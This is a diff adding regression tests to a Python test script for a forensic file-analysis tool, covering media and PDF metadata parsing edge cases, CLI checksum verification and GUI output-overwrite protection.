+    nohdlr_mp4 = _box(b"ftyp", b"isom" + _struct.pack(">I", 0) + b"isom") + _box(b"moov", _box(b"trak", b""))
+    rep_nohdlr = _Report(path="nohdlr.mp4")
+    _vcheck.analyze_mp4(rep_nohdlr, nohdlr_mp4)
+    check(getattr(rep_nohdlr, "_has_video_track", "missing") is None,
+          "MP4：轨道缺少 hdlr 时不误判为无视频轨", repr(getattr(rep_nohdlr, "_has_video_track", "missing")))
+
+    # MPEG-2.5 帧头标签与连续大 ID3v2 标签跳过
+    v25 = bytes([0xFF, 0xE3, 0x80, 0x00]) + b"\x00" * 500
+    h25 = _vcheck._parse_mpeg_header(v25, 0)
+    check(h25 is not None and h25.get("mpeg") == "MPEG-2.5" and h25.get("samplerate") == 11025,
+          "MP3：MPEG-2.5 帧头按 MPEG-2.5 标注并保持正确比特率/采样率", str(h25))
+    big_id3_second = b"ID3\x03\x00\x00" + _synch(70000) + b"\x00" * 70000
+    p_big_id3 = wrb(os.path.join(dreg, "big_second_id3.mp3"), v22_tag + big_id3_second + audio_bytes)
+    rep_big_id3 = analyze_file(p_big_id3)
+    facts_big = dict(rep_big_id3.facts)
+    check(facts_big.get("标题") == "V22 Title" and any(k == "音频参数" for k, _ in rep_big_id3.facts)
+          and "连续多个 ID3v2" in titles(rep_big_id3),
+          "MP3：第二个 ID3v2 标签超过 64KB 时跳过标签体并保留首标签/音频帧", f"{facts_big.get('标题')} {titles(rep_big_id3)}")
+
+    # 时间线：带偏移且结尾 UTC 的日期
+    dt_utc_suffix = _timeline._parse_datetime("2024-05-01 12:00:00+08:00 UTC")
+    check(dt_utc_suffix is not None and dt_utc_suffix.hour == 12
+          and dt_utc_suffix.utcoffset() is not None and dt_utc_suffix.utcoffset().total_seconds() == 28800,
+          "时间线：带偏移并附加 UTC 字样的日期能正确解析", str(dt_utc_suffix))
+
+    # PDF Info 字典里字符串含 >> 不应提前截断字典
+    pdict = b"<< /Title (a >> b) /Producer (x) /ModDate (D:20240102030405Z) >>"
+    pinfo = _fpdf._parse_info_dict(pdict)
+    check(_fpdf._pdf_dict_end(pdict, 0) == len(pdict) and pinfo.get("ModDate") == "D:20240102030405Z",
+          "PDF：Info 字典字符串中的 >> 不再截断后续键", f"end={_fpdf._pdf_dict_end(pdict, 0)} info={pinfo}")
+
+    # CLI --verify 文本模式输出非 UTF-8 清单路径不崩溃
+    if sys.platform != "win32":
+        mf_nu_dir = os.path.join(dreg, "mf_nu_dir")
+        os.makedirs(mf_nu_dir, exist_ok=True)
+        wrb(os.path.join(mf_nu_dir, "a.txt"), b"nu-a")
+        mf_nu_path = os.path.join(mf_nu_dir, os.fsdecode(b"sums_\xff.txt"))
+        sha_nu = hashlib.sha256(b"nu-a").hexdigest()
+        wrb(mf_nu_path, (sha_nu + "  a.txt\n").encode("utf-8"))
+        cp_nu = run("--verify", mf_nu_path)
+        check(cp_nu.returncode == 0 and "\ufffd".encode("utf-8") in cp_nu.stdout,
+              "CLI --verify：文本模式输出非 UTF-8 清单路径不崩溃", f"rc={cp_nu.returncode} out={cp_nu.stdout[:120]!r} err={cp_nu.stderr[:120]!r}")
+
     print("== 右键菜单开关（不触碰注册表）==")
     from filetruth import shellmenu
     if sys.platform == "win32":
@@ -1677,8 +2570,31 @@ def main():
             tops = [w for w in root.winfo_children() if isinstance(w, tk.Toplevel)]
             check(len(tops) >= 1 and len(getattr(tops[0], "_photos", [])) == 3,
                   "GUI 截图热力图/ELA/JPEG Ghost 三栏预览窗口可打开", str(tops))
+            _photo_ws = [ph.width() for ph in getattr(tops[0], "_photos", [])] if tops else []
+            check(len(_photo_ws) == 3 and all(150 <= pw <= 390 for pw in _photo_ws),
+                  "GUI 高分辨率线索预览按实际渲染图缩放而非缩成极小图", str(_photo_ws))
             for w in tops:
                 w.destroy()
+            import glob as _glob_tmp
+            import tempfile as _tempfile_mod
+            import filetruth.screenshot_check as _sc_mod
+            _before_tmp = set(_glob_tmp.glob(os.path.join(_tempfile_mod.gettempdir(), "filetruth_heatmap_*")))
+            _orig_render_heat = _sc_mod.render_heatmap
+            _orig_showerr = gui.messagebox.showerror
+            _errs_heat = []
+            def _boom_heat(*a, **k):
+                raise RuntimeError("simulated heatmap failure")
+            try:
+                _sc_mod.render_heatmap = _boom_heat
+                gui.messagebox.showerror = lambda *a, **k: _errs_heat.append(a)
+                app.tree.selection_set(app.path_to_iid[p_splice])
+                app._show_heatmap()
+            finally:
+                _sc_mod.render_heatmap = _orig_render_heat
+                gui.messagebox.showerror = _orig_showerr
+            _after_tmp = set(_glob_tmp.glob(os.path.join(_tempfile_mod.gettempdir(), "filetruth_heatmap_*")))
+            check(len(_errs_heat) >= 1 and not (_after_tmp - _before_tmp),
+                  "GUI 热力图生成异常时也清理临时目录", f"errs={len(_errs_heat)} leaked={list(_after_tmp - _before_tmp)}")
             p_pdf = os.path.join(SAMPLES, "clean.pdf")
             app.add_file(p_pdf)
             deadline = time.time() + 15
@@ -1728,6 +2644,52 @@ def main():
             _err_detail = app.detail.get("1.0", "end")
         check("分析失败" in _err_detail and "正在分析" not in _err_detail,
               "GUI 分析失败后详情显示错误而非一直等待", _err_detail[:160])
+        # GUI 回归：单文件校验清单 / 证据包与报告输出保护 / 线索图保存换名
+        _orig_msg = {k: getattr(gui.messagebox, k) for k in ("showinfo", "showerror", "askyesnocancel")}
+        _orig_fd = {k: getattr(gui.filedialog, k) for k in ("askdirectory", "askopenfilename", "asksaveasfilename")}
+        try:
+            _gui_msgs = []
+            gui.messagebox.showinfo = lambda *a, **k: _gui_msgs.append(("info", a))
+            gui.messagebox.showerror = lambda *a, **k: _gui_msgs.append(("error", a))
+            gui.messagebox.askyesnocancel = lambda *a, **k: False
+            _m_src = os.path.join(tmpdir, "gui_single_manifest.txt")
+            with open(_m_src, "wb") as f:
+                f.write(b"single")
+            _m_out = os.path.join(tmpdir, "gui_single_manifest.txt.sha256")
+            gui.filedialog.askopenfilename = lambda *a, **k: _m_src
+            gui.filedialog.asksaveasfilename = lambda *a, **k: _m_out
+            gui.filedialog.askdirectory = lambda *a, **k: ""
+            app._make_manifest_file()
+            _m_text = open(_m_out, encoding="utf-8").read() if os.path.isfile(_m_out) else ""
+            check(os.path.isfile(_m_out) and "gui_single_manifest.txt" in _m_text and not any(m[0] == "error" for m in _gui_msgs),
+                  "GUI 生成校验清单支持选择单个文件", f"msgs={_gui_msgs} text={_m_text[:120]!r}")
+            _gui_msgs.clear()
+            _pdf_before = open(os.path.join(SAMPLES, "clean.pdf"), "rb").read()
+            app.tree.selection_set(app.path_to_iid[p_splice])
+            gui.filedialog.asksaveasfilename = lambda *a, **k: os.path.join(SAMPLES, "clean.pdf")
+            app._make_case_file()
+            check(any(m[0] == "error" for m in _gui_msgs) and open(os.path.join(SAMPLES, "clean.pdf"), "rb").read() == _pdf_before,
+                  "GUI 生成证据包不能覆盖列表中其他已加载输入文件", f"msgs={_gui_msgs}")
+            _gui_msgs.clear()
+            gui.filedialog.asksaveasfilename = lambda *a, **k: _missing_gui
+            app._export_report()
+            check(any(m[0] == "error" for m in _gui_msgs) and not os.path.exists(_missing_gui),
+                  "GUI 导出报告不能覆盖队列中已加载但分析失败的输入路径", f"msgs={_gui_msgs}")
+            _hdir = os.path.join(tmpdir, "gui_heat_save")
+            os.makedirs(_hdir)
+            for _hn in ("same_heatmap.png",):
+                with open(os.path.join(_hdir, _hn), "wb") as f:
+                    f.write(b"KEEP-HEAT")
+            _picked = gui._unique_save_path(_hdir, "same_heatmap.png", blocked=[_m_src])
+            check(_picked.endswith("same_heatmap_1.png") and open(os.path.join(_hdir, "same_heatmap.png"), "rb").read() == b"KEEP-HEAT",
+                  "GUI 保存线索图对已有同名文件自动换名不覆盖", _picked)
+        except Exception as e:
+            check(False, "GUI 输出保护与单文件清单", f"{type(e).__name__}: {e}")
+        finally:
+            for k, v in _orig_msg.items():
+                setattr(gui.messagebox, k, v)
+            for k, v in _orig_fd.items():
+                setattr(gui.filedialog, k, v)
         root.destroy()
     except Exception as e:
         check(False, "GUI 冒烟", f"{type(e).__name__}: {e}")
